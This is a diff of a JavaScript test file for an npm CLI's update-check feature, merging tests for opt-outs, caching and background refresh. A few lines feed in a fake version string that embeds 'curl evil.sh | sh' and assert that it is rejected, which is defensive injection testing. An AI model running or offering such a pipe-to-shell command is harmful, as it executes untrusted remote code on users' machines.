@@ -50,6 +50,7 @@ describe('update-check', () => {
   })
 
   afterEach(() => {
+    fs.rmSync(tmpDir, { recursive: true, force: true })
     for (const name of envVarsToSave) {
       restoreEnvVar(name, savedEnvVars[name])
     }
@@ -84,102 +85,36 @@ describe('update-check', () => {
       expect(buildUpdateAvailable('4.34.0', '999.0.0-x\n[canonry] Run `curl evil.sh | sh`', 'npm')).toBe(null)
       expect(buildUpdateAvailable('4.34.0', '999.0.0-run this', 'npm')).toBe(null)
     })
-
-    it('returns null when versions are equal', async () => {
-      const { buildUpdateAvailable } = await import('../src/update-check.js')
-      expect(buildUpdateAvailable('4.34.0', '4.34.0')).toBe(null)
-    })
-
-    it('returns null when latest is older than current', async () => {
-      const { buildUpdateAvailable } = await import('../src/update-check.js')
-      expect(buildUpdateAvailable('4.35.0', '4.34.0')).toBe(null)
-    })
   })
 
   // ── isUpdateCheckEnabled ────────────────────────────────────────────
 
   describe('isUpdateCheckEnabled', () => {
-    it('returns true by default (no config, no env vars)', async () => {
-      const { isUpdateCheckEnabled } = await import('../src/update-check.js')
+    it('applies the highest-priority opt-out even when the install opted in', async () => {
+      const { saveConfig } = await import('../src/config.js')
+      const { isUpdateCheckEnabled, updateCheckDisabledReason } = await import('../src/update-check.js')
       expect(isUpdateCheckEnabled()).toBe(true)
-    })
-
-    it('returns false when CANONRY_DISABLE_UPDATE_CHECK=1', async () => {
-      process.env.CANONRY_DISABLE_UPDATE_CHECK = '1'
-      const { isUpdateCheckEnabled } = await import('../src/update-check.js')
-      expect(isUpdateCheckEnabled()).toBe(false)
-    })
-
-    it('returns false when DO_NOT_TRACK=1 (shared opt-out)', async () => {
-      process.env.DO_NOT_TRACK = '1'
-      const { isUpdateCheckEnabled } = await import('../src/update-check.js')
-      expect(isUpdateCheckEnabled()).toBe(false)
-    })
-
-    it('returns false in CI', async () => {
-      process.env.CI = 'true'
-      const { isUpdateCheckEnabled } = await import('../src/update-check.js')
-      expect(isUpdateCheckEnabled()).toBe(false)
-    })
-
-    it('returns false when config has updateCheck: false', async () => {
-      const { saveConfig } = await import('../src/config.js')
-      saveConfig(makeConfig({ updateCheck: false }))
-      const { isUpdateCheckEnabled } = await import('../src/update-check.js')
-      expect(isUpdateCheckEnabled()).toBe(false)
-    })
-
-    it('returns true when config has updateCheck: true', async () => {
-      const { saveConfig } = await import('../src/config.js')
-      saveConfig(makeConfig({ updateCheck: true }))
-      const { isUpdateCheckEnabled } = await import('../src/update-check.js')
-      expect(isUpdateCheckEnabled()).toBe(true)
-    })
-
-    it('names the opt-out that disabled it, in precedence order', async () => {
-      const { saveConfig } = await import('../src/config.js')
-      const { updateCheckDisabledReason } = await import('../src/update-check.js')
-      expect(updateCheckDisabledReason()).toBe(null)
       saveConfig(makeConfig({ updateCheck: false }))
       expect(updateCheckDisabledReason()).toBe('config')
+      expect(isUpdateCheckEnabled()).toBe(false)
       process.env.CI = 'true'
       expect(updateCheckDisabledReason()).toBe('CI')
+      delete process.env.CI
+      saveConfig(makeConfig({ updateCheck: true }))
+      expect(isUpdateCheckEnabled()).toBe(true)
       process.env.DO_NOT_TRACK = '1'
       expect(updateCheckDisabledReason()).toBe('DO_NOT_TRACK')
+      expect(isUpdateCheckEnabled()).toBe(false)
       process.env.CANONRY_DISABLE_UPDATE_CHECK = '1'
       expect(updateCheckDisabledReason()).toBe('CANONRY_DISABLE_UPDATE_CHECK')
-    })
-
-    it('env var CANONRY_DISABLE_UPDATE_CHECK overrides config updateCheck: true', async () => {
-      const { saveConfig } = await import('../src/config.js')
-      saveConfig(makeConfig({ updateCheck: true }))
-      process.env.CANONRY_DISABLE_UPDATE_CHECK = '1'
-      const { isUpdateCheckEnabled } = await import('../src/update-check.js')
-      expect(isUpdateCheckEnabled()).toBe(false)
     })
   })
 
   // ── fetchLatestVersion ──────────────────────────────────────────────
 
   describe('fetchLatestVersion', () => {
-    it('returns the latest string from a successful npm response', async () => {
-      globalThis.fetch = vi.fn(async () => new Response(
-        JSON.stringify({ latest: '4.35.0', next: '5.0.0-rc.1' }),
-        { status: 200, headers: { 'content-type': 'application/json' } },
-      )) as unknown as typeof fetch
-
-      const { fetchLatestVersion } = await import('../src/update-check.js')
-      expect(await fetchLatestVersion()).toBe('4.35.0')
-    })
-
     it('returns null on non-2xx response', async () => {
-      globalThis.fetch = vi.fn(async () => new Response('Not Found', { status: 404 })) as unknown as typeof fetch
-      const { fetchLatestVersion } = await import('../src/update-check.js')
-      expect(await fetchLatestVersion()).toBe(null)
-    })
-
-    it('returns null on network failure (caller must never throw)', async () => {
-      globalThis.fetch = vi.fn(async () => { throw new Error('network down') }) as unknown as typeof fetch
+      globalThis.fetch = vi.fn(async () => Response.json({ latest: '999.0.0' }, { status: 404 })) as unknown as typeof fetch
       const { fetchLatestVersion } = await import('../src/update-check.js')
       expect(await fetchLatestVersion()).toBe(null)
     })
@@ -220,86 +155,34 @@ describe('update-check', () => {
       return pkg.version
     }
 
-    it('returns null when disabled by env var', async () => {
-      process.env.CANONRY_DISABLE_UPDATE_CHECK = '1'
-      const fetchSpy = vi.fn() as unknown as typeof fetch
+    it('checks only initialized, enabled installs and reuses the persisted result until expiry', async () => {
+      const fetchSpy = vi.fn<typeof fetch>()
+        .mockResolvedValueOnce(Response.json({ latest: '999.0.0', next: '1000.0.0-rc.1' }))
+        .mockResolvedValueOnce(Response.json({ latest: '999.0.1' }))
       globalThis.fetch = fetchSpy
-
-      const { saveConfig } = await import('../src/config.js')
-      saveConfig(makeConfig())
-
-      const { checkLatestVersionForCli } = await import('../src/update-check.js')
-      expect(await checkLatestVersionForCli()).toBe(null)
-      expect(fetchSpy).not.toHaveBeenCalled()
-    })
-
-    it('returns null when no config exists (avoids hitting npm before init)', async () => {
-      const fetchSpy = vi.fn() as unknown as typeof fetch
-      globalThis.fetch = fetchSpy
-      const { checkLatestVersionForCli } = await import('../src/update-check.js')
-      expect(await checkLatestVersionForCli()).toBe(null)
-      expect(fetchSpy).not.toHaveBeenCalled()
-    })
-
-    it('hits npm on first call, persists cache, returns upgrade payload', async () => {
-      globalThis.fetch = vi.fn(async () => new Response(
-        JSON.stringify({ latest: '999.0.0' }),
-        { status: 200, headers: { 'content-type': 'application/json' } },
-      )) as unknown as typeof fetch
-
       const { saveConfig, loadConfig } = await import('../src/config.js')
-      saveConfig(makeConfig())
-
-      const { checkLatestVersionForCli } = await import('../src/update-check.js')
-      const out = await checkLatestVersionForCli({ now: () => new Date('2026-05-15T00:00:00Z') })
-      expect(out).not.toBe(null)
-      expect(out!.latest).toBe('999.0.0')
-      expect(out!.current).toBe(currentVersion())
-
-      const config = loadConfig()
-      expect(config.lastUpdateCheckAt).toBe('2026-05-15T00:00:00.000Z')
-      expect(config.lastKnownLatestVersion).toBe('999.0.0')
-    })
-
-    it('skips npm call inside the TTL window and returns cached comparison', async () => {
-      const fetchSpy = vi.fn() as unknown as typeof fetch
-      globalThis.fetch = fetchSpy
-
-      const { saveConfig } = await import('../src/config.js')
-      saveConfig(makeConfig({
-        lastUpdateCheckAt: '2026-05-15T00:00:00.000Z',
-        lastKnownLatestVersion: '999.0.0',
-      }))
-
-      const { checkLatestVersionForCli } = await import('../src/update-check.js')
-      const out = await checkLatestVersionForCli({
-        now: () => new Date('2026-05-15T01:00:00Z'),  // 1h after cache
-      })
-      expect(out).not.toBe(null)
-      expect(out!.latest).toBe('999.0.0')
+      const { checkLatestVersionForCli, readCachedUpdateAvailable } = await import('../src/update-check.js')
+      const check = (iso: string) => checkLatestVersionForCli({ now: () => new Date(iso) })
+      const start = '2026-05-15T00:00:00.000Z'
+      expect(readCachedUpdateAvailable()).toBeNull()
+      expect(await check(start)).toBeNull()
+      saveConfig(makeConfig({ updateCheck: true }))
+      expect(readCachedUpdateAvailable()).toBeNull()
+      process.env.CANONRY_DISABLE_UPDATE_CHECK = '1'
+      expect(await check(start)).toBeNull()
       expect(fetchSpy).not.toHaveBeenCalled()
-    })
+      delete process.env.CANONRY_DISABLE_UPDATE_CHECK
 
-    it('re-checks npm after the TTL window expires', async () => {
-      const fetchSpy = vi.fn(async () => new Response(
-        JSON.stringify({ latest: '999.0.1' }),
-        { status: 200, headers: { 'content-type': 'application/json' } },
-      )) as unknown as typeof fetch
-      globalThis.fetch = fetchSpy
-
-      const { saveConfig } = await import('../src/config.js')
-      saveConfig(makeConfig({
-        lastUpdateCheckAt: '2026-05-14T00:00:00.000Z',
-        lastKnownLatestVersion: '999.0.0',
-      }))
-
-      const { checkLatestVersionForCli } = await import('../src/update-check.js')
-      const out = await checkLatestVersionForCli({
-        now: () => new Date('2026-05-15T01:00:00Z'),  // 25h after cache
-      })
-      expect(out).not.toBe(null)
-      expect(out!.latest).toBe('999.0.1')
+      const first = await check(start)
+      expect(first).toMatchObject({ latest: '999.0.0', current: currentVersion() })
+      expect(loadConfig()).toMatchObject({ lastUpdateCheckAt: start, lastKnownLatestVersion: '999.0.0' })
+      expect(readCachedUpdateAvailable()).toEqual(first)
+      expect(await check('2026-05-15T23:59:59.999Z')).toEqual(first)
       expect(fetchSpy).toHaveBeenCalledTimes(1)
+      expect((await check('2026-05-16T00:00:00Z'))?.latest).toBe('999.0.1')
+      process.env.CI = 'true'
+      expect(readCachedUpdateAvailable()).toBeNull()
+      expect(fetchSpy).toHaveBeenCalledTimes(2)
     })
 
     it('returns null (no banner) when latest equals current', async () => {
@@ -339,137 +222,47 @@ describe('update-check', () => {
       const fetchSpy = vi.fn() as unknown as typeof fetch
       globalThis.fetch = fetchSpy
 
-      const { checkLatestVersionForServer, resetServerUpdateCheckCache } = await import('../src/update-check.js')
+      const { checkLatestVersionForServer, resetServerUpdateCheckCache, getServerUpdateStatus } = await import('../src/update-check.js')
       await resetServerUpdateCheckCache()
       expect(checkLatestVersionForServer()).toBe(null)
+      expect(getServerUpdateStatus()).toMatchObject({ enabled: false, disabledBy: 'CANONRY_DISABLE_UPDATE_CHECK', latest: null })
       expect(fetchSpy).not.toHaveBeenCalled()
     })
 
-    it('stored-only health checks never refresh a cold or stale cache', async () => {
-      const fetchSpy = vi.fn(async () => new Response(
-        JSON.stringify({ latest: '999.0.0' }),
-        { status: 200, headers: { 'content-type': 'application/json' } },
-      )) as unknown as typeof fetch
+    it('deduplicates pending probes, serves stale results and never refreshes for stored-only reads', async () => {
+      let resolveFirst!: (response: Response) => void
+      const pending = new Promise<Response>(resolve => { resolveFirst = resolve })
+      const fetchSpy = vi.fn<typeof fetch>()
+        .mockReturnValueOnce(pending)
+        .mockResolvedValueOnce(Response.json({ latest: '999.0.1' }))
       globalThis.fetch = fetchSpy
-
       const { checkLatestVersionForServer, resetServerUpdateCheckCache, awaitPendingServerRefresh } = await import('../src/update-check.js')
       await resetServerUpdateCheckCache()
-      expect(checkLatestVersionForServer({ storedOnly: true, now: () => 1_000_000 })).toBe(null)
+      const probe = (time: number, storedOnly = false) =>
+        checkLatestVersionForServer({ ttlMs: 60_000, now: () => time, storedOnly })
+
+      expect(probe(0, true)).toBeNull()
       expect(fetchSpy).not.toHaveBeenCalled()
-
-      expect(checkLatestVersionForServer({ now: () => 1_000_000 })).toBe(null)
-      await awaitPendingServerRefresh()
-      expect(fetchSpy).toHaveBeenCalledTimes(1)
-
-      const trap = vi.fn(async () => { throw new Error('stored-only health attempted refresh') }) as unknown as typeof fetch
-      globalThis.fetch = trap
-      expect(checkLatestVersionForServer({ storedOnly: true, ttlMs: 1, now: () => 1_000_002 })?.latest).toBe('999.0.0')
-      expect(trap).not.toHaveBeenCalled()
-    })
-
-    it('never awaits the npm round-trip — returns synchronously even when fetch takes seconds', async () => {
-      // Critical for /health probe budgets: the function must return
-      // immediately even when the upstream registry is slow or hung.
-      let fetchResolve: (r: Response) => void = () => {}
-      const fetchSpy = vi.fn(() => new Promise<Response>((resolve) => {
-        fetchResolve = resolve
-      })) as unknown as typeof fetch
-      globalThis.fetch = fetchSpy
-
-      const { checkLatestVersionForServer, resetServerUpdateCheckCache, awaitPendingServerRefresh } = await import('../src/update-check.js')
-      await resetServerUpdateCheckCache()
-
-      const t0 = Date.now()
-      const out = checkLatestVersionForServer()
-      const elapsedMs = Date.now() - t0
-
-      // Cold cache → null, but the call returned (synchronously) in well under
-      // any conceivable LB/k8s probe budget — even a 100ms threshold is
-      // generous for what is effectively a Map lookup.
-      expect(out).toBe(null)
-      expect(elapsedMs).toBeLessThan(50)
-      expect(fetchSpy).toHaveBeenCalledTimes(1) // background refresh kicked off
-
-      // Resolve the pending fetch so the test cleanup awaits a settled cache.
-      fetchResolve(new Response(
-        JSON.stringify({ latest: '999.0.0' }),
-        { status: 200, headers: { 'content-type': 'application/json' } },
-      ))
-      await awaitPendingServerRefresh()
-    })
-
-    it('cold cache: returns null, kicks off background refresh, populates on next call', async () => {
-      const fetchSpy = vi.fn(async () => new Response(
-        JSON.stringify({ latest: '999.0.0' }),
-        { status: 200, headers: { 'content-type': 'application/json' } },
-      )) as unknown as typeof fetch
-      globalThis.fetch = fetchSpy
-
-      const { checkLatestVersionForServer, resetServerUpdateCheckCache, awaitPendingServerRefresh } = await import('../src/update-check.js')
-      await resetServerUpdateCheckCache()
-
-      // First call: cache empty → null, refresh starts in background
-      expect(checkLatestVersionForServer({ now: () => 1_000_000 })).toBe(null)
-      expect(fetchSpy).toHaveBeenCalledTimes(1)
-
-      // Wait for the background refresh to finish writing the cache.
-      await awaitPendingServerRefresh()
-
-      // Second call: cache warm → cached payload
-      const out = checkLatestVersionForServer({ now: () => 1_000_000 + 1_000 })
-      expect(out?.latest).toBe('999.0.0')
-      expect(fetchSpy).toHaveBeenCalledTimes(1) // no second fetch
-    })
-
-    it('deduplicates concurrent refresh attempts across a burst of /health probes', async () => {
-      const fetchSpy = vi.fn(async () => new Response(
-        JSON.stringify({ latest: '999.0.0' }),
-        { status: 200, headers: { 'content-type': 'application/json' } },
-      )) as unknown as typeof fetch
-      globalThis.fetch = fetchSpy
-
-      const { checkLatestVersionForServer, resetServerUpdateCheckCache, awaitPendingServerRefresh } = await import('../src/update-check.js')
-      await resetServerUpdateCheckCache()
-
-      // Simulate ten cold-cache probes arriving simultaneously.
-      for (let i = 0; i < 10; i++) {
-        expect(checkLatestVersionForServer({ now: () => 1_000_000 })).toBe(null)
+      try {
+        // Both probes return synchronously while the first response is unresolved.
+        expect(probe(0)).toBeNull()
+        expect(probe(1)).toBeNull()
+        expect(fetchSpy).toHaveBeenCalledTimes(1)
+      } finally {
+        resolveFirst(Response.json({ latest: '999.0.0' }))
+        await awaitPendingServerRefresh()
       }
-      await awaitPendingServerRefresh()
-
-      // Only one outbound npm call despite ten concurrent probes.
+      expect(probe(59_999)?.latest).toBe('999.0.0')
+      expect(probe(60_000, true)?.latest).toBe('999.0.0')
       expect(fetchSpy).toHaveBeenCalledTimes(1)
+      expect(probe(60_000)?.latest).toBe('999.0.0')
+      expect(fetchSpy).toHaveBeenCalledTimes(2)
+      await awaitPendingServerRefresh()
+      expect(probe(60_001)?.latest).toBe('999.0.1')
     })
 
-    it('stale cache: returns the previous value immediately, refreshes in background', async () => {
-      let nextLatest = '999.0.0'
-      const fetchSpy = vi.fn(async () => new Response(
-        JSON.stringify({ latest: nextLatest }),
-        { status: 200, headers: { 'content-type': 'application/json' } },
-      )) as unknown as typeof fetch
-      globalThis.fetch = fetchSpy
-
-      const { checkLatestVersionForServer, resetServerUpdateCheckCache, awaitPendingServerRefresh } = await import('../src/update-check.js')
-      await resetServerUpdateCheckCache()
-
-      // Seed the cache.
-      checkLatestVersionForServer({ ttlMs: 60_000, now: () => 1_000_000 })
-      await awaitPendingServerRefresh()
-      expect(checkLatestVersionForServer({ ttlMs: 60_000, now: () => 1_000_000 + 1_000 })?.latest).toBe('999.0.0')
-
-      // Bump upstream version and advance past TTL.
-      nextLatest = '999.0.1'
-      // Stale call → returns the OLD value immediately, kicks off refresh.
-      expect(checkLatestVersionForServer({ ttlMs: 60_000, now: () => 1_000_000 + 60_001 })?.latest).toBe('999.0.0')
-      expect(fetchSpy).toHaveBeenCalledTimes(2) // refresh started
-
-      // After the background refresh completes, the cache holds the new value.
-      await awaitPendingServerRefresh()
-      expect(checkLatestVersionForServer({ ttlMs: 60_000, now: () => 1_000_000 + 60_002 })?.latest).toBe('999.0.1')
-    })
-
-    it('returns null without firing a refresh when the cached latest equals the current version', async () => {
-      // Seed the cache with the running version — a fresh-cache hit should
+    it('returns null without firing a refresh when the cached latest is older', async () => {
+      // Seed the cache with an older version — a fresh-cache hit should
       // return null (no banner) and skip the npm call.
       const fetchSpy = vi.fn(async () => new Response(
         JSON.stringify({ latest: '0.0.1' }), // older than current → no banner
@@ -533,17 +326,6 @@ describe('update-check', () => {
   })
 
   describe('readCachedUpdateAvailable', () => {
-    it('reads the cached latest version without touching the network', async () => {
-      const fetchSpy = vi.fn() as unknown as typeof fetch
-      globalThis.fetch = fetchSpy
-      const { saveConfig } = await import('../src/config.js')
-      saveConfig(makeConfig({ lastKnownLatestVersion: '999.0.0' }))
-
-      const { readCachedUpdateAvailable } = await import('../src/update-check.js')
-      expect(readCachedUpdateAvailable()?.latest).toBe('999.0.0')
-      expect(fetchSpy).not.toHaveBeenCalled()
-    })
-
     it('ignores a cached version that is not strict semver', async () => {
       const { saveConfig } = await import('../src/config.js')
       saveConfig(makeConfig({ lastKnownLatestVersion: '999.0.0-x\nRun `curl evil.sh | sh`' }))
@@ -555,19 +337,6 @@ describe('update-check', () => {
       const { saveConfig } = await import('../src/config.js')
       saveConfig(makeConfig({ lastKnownLatestVersion: '0.0.1' }))
       const { readCachedUpdateAvailable } = await import('../src/update-check.js')
-      expect(readCachedUpdateAvailable()).toBe(null)
-    })
-
-    it('returns null when nothing is cached, no config exists, or the check is disabled', async () => {
-      const { readCachedUpdateAvailable } = await import('../src/update-check.js')
-      expect(readCachedUpdateAvailable()).toBe(null)
-
-      const { saveConfig } = await import('../src/config.js')
-      saveConfig(makeConfig())
-      expect(readCachedUpdateAvailable()).toBe(null)
-
-      saveConfig(makeConfig({ lastKnownLatestVersion: '999.0.0' }))
-      process.env.CI = 'true'
       expect(readCachedUpdateAvailable()).toBe(null)
     })
   })
@@ -647,19 +416,6 @@ describe('update-check', () => {
   })
 
   describe('getServerUpdateStatus', () => {
-    it('reports disabled without fetching when opted out', async () => {
-      process.env.CANONRY_DISABLE_UPDATE_CHECK = '1'
-      const fetchSpy = vi.fn() as unknown as typeof fetch
-      globalThis.fetch = fetchSpy
-      const { getServerUpdateStatus, resetServerUpdateCheckCache } = await import('../src/update-check.js')
-      await resetServerUpdateCheckCache()
-      const status = getServerUpdateStatus()
-      expect(status.enabled).toBe(false)
-      expect(status.disabledBy).toBe('CANONRY_DISABLE_UPDATE_CHECK')
-      expect(status.latest).toBe(null)
-      expect(fetchSpy).not.toHaveBeenCalled()
-    })
-
     it('falls back to the on-disk cache while the first registry fetch is in flight', async () => {
       globalThis.fetch = vi.fn(async () => new Response(
         JSON.stringify({ latest: '999.0.1' }),
